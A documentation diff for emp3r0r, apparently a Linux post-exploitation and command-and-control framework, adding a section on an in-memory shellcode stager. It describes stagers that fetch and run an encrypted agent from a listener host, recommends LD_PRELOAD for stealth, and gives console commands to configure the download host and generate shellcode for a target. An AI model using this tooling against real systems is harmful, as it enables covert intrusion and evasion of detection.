@@ -1,8 +1,12 @@
 # Linux Stager
 
-The Linux stager is a small executable or shared library designed to download and execute the full emp3r0r agent payload. It supports AES encryption and compression to evade detection and ensure secure delivery.
+emp3r0r provides two types of stagers for Linux: the standard `stager` module and the advanced `shellcode_stager` module.
 
-## Features
+## Standard Stager (`stager`)
+
+The standard Linux stager is a small executable or shared library designed to download and execute the full emp3r0r agent payload. It supports AES encryption and compression to evade detection and ensure secure delivery.
+
+### Features
 
 - **Small Footprint**: Minimal code to download and execute the agent.
 - **Encryption**: Uses AES-128-CTR to decrypt the payload.
@@ -11,11 +15,11 @@ The Linux stager is a small executable or shared library designed to download an
 - **Formats**: Can be built as an ELF executable or a Shared Object (`.so`).
 - **Stealth**: The `.so` format is **highly recommended** for stealth. It can be loaded into existing processes or executed via `LD_PRELOAD`, making it significantly harder to detect compared to a standalone executable.
 
-## Configuration
+### Configuration
 
 The stager is configured via the `stager` module in the emp3r0r console.
 
-### Options
+#### Options
 
 | Option          | Description                                                             | Default |
 | :-------------- | :---------------------------------------------------------------------- | :------ |
@@ -27,7 +31,7 @@ The stager is configured via the `stager` module in the emp3r0r console.
 | `DOWNLOAD_KEY`  | The AES key used to encrypt the payload.                                |         |
 | `LISTENER_TYPE` | Listener protocol type: `HTTP`, `TCP`, or `UDP`.                        | `HTTP`  |
 
-## Usage
+### Usage
 
 1.  **Start the Listener**: Serve the encrypted agent payload with the emp3r0r listener (you can reverse proxy it, but the stager cannot pull from arbitrary servers).
 2.  **Configure Stager**:
@@ -67,9 +71,48 @@ The stager is configured via the `stager` module in the emp3r0r console.
 
 With this flow, the stager decrypts in memory, launches the agent, and the agent waits on your indicator before calling C2, improving covertness.
 
+## Shellcode Stager (`shellcode_stager`)
+
+The `shellcode_stager` module is an advanced stager that loads the agent payload directly from memory, similar to sRDI (Shellcode Reflective DLL Injection) on Windows. This technique avoids writing the agent binary to disk, significantly improving stealth.
+
+### Features
+
+- **In-Memory Loading**: Loads ELF binaries directly from memory.
+- **Encryption & Compression**: Supports AES encryption and compression for the payload.
+- **Multiple Protocols**: Supports HTTP, TCP, and UDP for payload delivery.
+
+### Configuration
+
+Use the `shellcode_stager` module in the emp3r0r console.
+
+#### Options
+
+| Option          | Description                                                             | Default |
+| :-------------- | :---------------------------------------------------------------------- | :------ |
+| `LISTENER_TYPE` | Listener protocol type: `HTTP`, `TCP`, or `UDP`.                        | `HTTP`  |
+| `DOWNLOAD_HOST` | The host to download the payload from.                                  |         |
+| `DOWNLOAD_PORT` | The port to download the payload from.                                  | `8000`  |
+| `DOWNLOAD_PATH` | The path to download the payload from (HTTP only).                      | `/`     |
+| `DOWNLOAD_KEY`  | The key to decrypt the payload.                                         |         |
+
+### Usage
+
+1.  **Start the Listener**: Ensure your listener is running and serving the payload.
+2.  **Configure Stager**:
+    ```bash
+    use shellcode_stager
+    set LISTENER_TYPE HTTP
+    set DOWNLOAD_HOST 192.168.1.100
+    set DOWNLOAD_PORT 8080
+    set DOWNLOAD_PATH /agent.enc
+    set DOWNLOAD_KEY my_secret_key
+    run
+    ```
+3.  **Deploy**: The module will generate a shellcode payload that you can inject or execute on the target.
+
 ## Manual Compilation
 
-You can also manually compile the stager from source located in `core/modules/stager/`.
+You can also manually compile the stagers from source located in `core/modules/stager/` and `core/modules/shellcode_stager/`.
 
 ```bash
 cd core/modules/stager
